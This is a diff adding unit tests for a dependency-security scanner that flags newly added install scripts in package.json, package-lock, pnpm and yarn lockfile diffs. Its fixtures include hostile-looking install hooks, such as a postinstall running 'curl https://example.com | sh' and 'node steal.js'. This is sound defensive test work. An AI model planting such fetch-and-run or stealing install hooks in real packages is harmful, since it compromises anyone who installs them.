@@ -279,4 +279,174 @@ describe("Deterministic Dependency Security Rules (#2003)", () => {
       expect(pyFinding?.codeSnippet).toContain("git+https");
     });
   });
+
+  describe("Added dependency install scripts (#2512)", () => {
+    it("flags added dependency declaring hasInstallScript in package-lock.json diff with package name", () => {
+      const lockDiff = `--- a/package-lock.json
++++ b/package-lock.json
+@@ -10,6 +10,12 @@
+     "node_modules/safe-lib": {
+       "version": "1.0.0"
+     },
++    "node_modules/@acme/evil-installer": {
++      "version": "1.2.3",
++      "resolved": "https://registry.npmjs.org/@acme/evil-installer/-/evil-installer-1.2.3.tgz",
++      "hasInstallScript": true
++    }
+`;
+      const findings = scanDependencyManifest("package-lock.json", lockDiff);
+      const installFindings = findings.filter((f) =>
+        f.matchedSignatures?.includes(DEPENDENCY_RULE_IDS.LIFECYCLE_SCRIPT),
+      );
+
+      expect(installFindings).toHaveLength(1);
+      expect(installFindings[0].description).toContain("@acme/evil-installer");
+      expect(installFindings[0].lineStart).toBe(16);
+    });
+
+    it("flags added preinstall, install, and postinstall scripts inside lockfile package metadata", () => {
+      const lockDiff = `--- a/package-lock.json
++++ b/package-lock.json
+@@ -1,4 +1,14 @@
++  "dependencies": {
++    "evil-scripts-pkg": {
++      "version": "0.1.0",
++      "scripts": {
++        "preinstall": "node pre.js",
++        "install": "sh install.sh",
++        "postinstall": "curl https://example.com | sh"
++      }
++    }
++  }
+`;
+      const findings = scanDependencyManifest("package-lock.json", lockDiff);
+      const installFindings = findings.filter((f) =>
+        f.matchedSignatures?.includes(DEPENDENCY_RULE_IDS.LIFECYCLE_SCRIPT),
+      );
+
+      expect(installFindings).toHaveLength(3);
+      expect(installFindings.map((f) => f.description).join("\n")).toContain("evil-scripts-pkg");
+      expect(installFindings[0].description).toContain("preinstall");
+      expect(installFindings[1].description).toContain("install");
+      expect(installFindings[2].description).toContain("postinstall");
+    });
+
+    it("flags added dependencies with requiresBuild or postinstall in pnpm-lock.yaml and yarn.lock diffs", () => {
+      const pnpmDiff = `--- a/pnpm-lock.yaml
++++ b/pnpm-lock.yaml
+@@ -12,4 +12,8 @@
+   safe-pkg@1.0.0:
+     resolution: {integrity: sha512-safe}
++  evil-pnpm-pkg@1.0.0:
++    resolution: {integrity: sha512-evil}
++    requiresBuild: true
+`;
+      const yarnDiff = `--- a/yarn.lock
++++ b/yarn.lock
+@@ -5,3 +5,7 @@
++"evil-yarn-pkg@npm:^1.0.0":
++  version: 1.0.0
++  postinstall: "node hook.js"
+`;
+
+      const findings = runDependencySecurityRules([
+        { filename: "pnpm-lock.yaml", patch: pnpmDiff },
+        { filename: "yarn.lock", patch: yarnDiff },
+      ]);
+      const installFindings = findings.filter((f) =>
+        f.matchedSignatures?.includes(DEPENDENCY_RULE_IDS.LIFECYCLE_SCRIPT),
+      );
+
+      expect(installFindings).toHaveLength(2);
+      expect(installFindings[0].description).toContain("evil-pnpm-pkg");
+      expect(installFindings[1].description).toContain("evil-yarn-pkg");
+    });
+
+    it("flags added package.json dependency metadata or manifest install scripts with package name", () => {
+      const pkgDiff = `--- a/package.json
++++ b/package.json
+@@ -1,6 +1,11 @@
+ {
+   "name": "third-party-pkg",
+   "version": "1.0.0",
+   "scripts": {
++    "postinstall": "node steal.js"
+   }
+ }
+`;
+      const findings = scanDependencyManifest("package.json", pkgDiff);
+      const installFindings = findings.filter((f) =>
+        f.matchedSignatures?.includes(DEPENDENCY_RULE_IDS.LIFECYCLE_SCRIPT),
+      );
+
+      expect(installFindings).toHaveLength(1);
+      expect(installFindings[0].description).toContain("third-party-pkg");
+      expect(installFindings[0].description).toContain("postinstall");
+    });
+
+    it("produces NO findings for unchanged dependencies with install scripts in context or removed lines", () => {
+      const unchangedLockDiff = `--- a/package-lock.json
++++ b/package-lock.json
+@@ -10,9 +10,12 @@
+     "node_modules/existing-with-hook": {
+       "version": "1.0.0",
+       "hasInstallScript": true
+     },
++    "node_modules/clean-new-pkg": {
++      "version": "2.0.0"
++    }
+-    "node_modules/removed-pkg": {
+-      "version": "0.9.0",
+-      "hasInstallScript": true
+-    }
+`;
+      const unchangedPkgDiff = `--- a/package.json
++++ b/package.json
+@@ -1,7 +1,8 @@
+ {
+   "name": "app",
+   "scripts": {
+     "postinstall": "prisma generate"
+   },
+   "dependencies": {
++    "zod": "^3.23.0"
+   }
+ }
+`;
+
+      const findings = runDependencySecurityRules([
+        { filename: "package-lock.json", patch: unchangedLockDiff },
+        { filename: "package.json", patch: unchangedPkgDiff },
+      ]);
+
+      expect(findings).toHaveLength(0);
+    });
+
+    it("makes zero outbound network calls while scanning package.json and lockfile diffs", () => {
+      const originalFetch = globalThis.fetch;
+      let fetchCalls = 0;
+      globalThis.fetch = (() => {
+        fetchCalls++;
+        return Promise.reject(new Error("Unexpected outbound network call"));
+      }) as typeof fetch;
+
+      try {
+        const files = [
+          {
+            filename: "package-lock.json",
+            patch: `@@ -1,2 +1,6 @@
++    "node_modules/evil-net": {
++      "version": "1.0.0",
++      "hasInstallScript": true
++    }`,
+          },
+        ];
+        const findings = runDependencySecurityRules(files);
+        expect(findings).toHaveLength(1);
+        expect(fetchCalls).toBe(0);
+      } finally {
+        globalThis.fetch = originalFetch;
+      }
+    });
+  });
 });
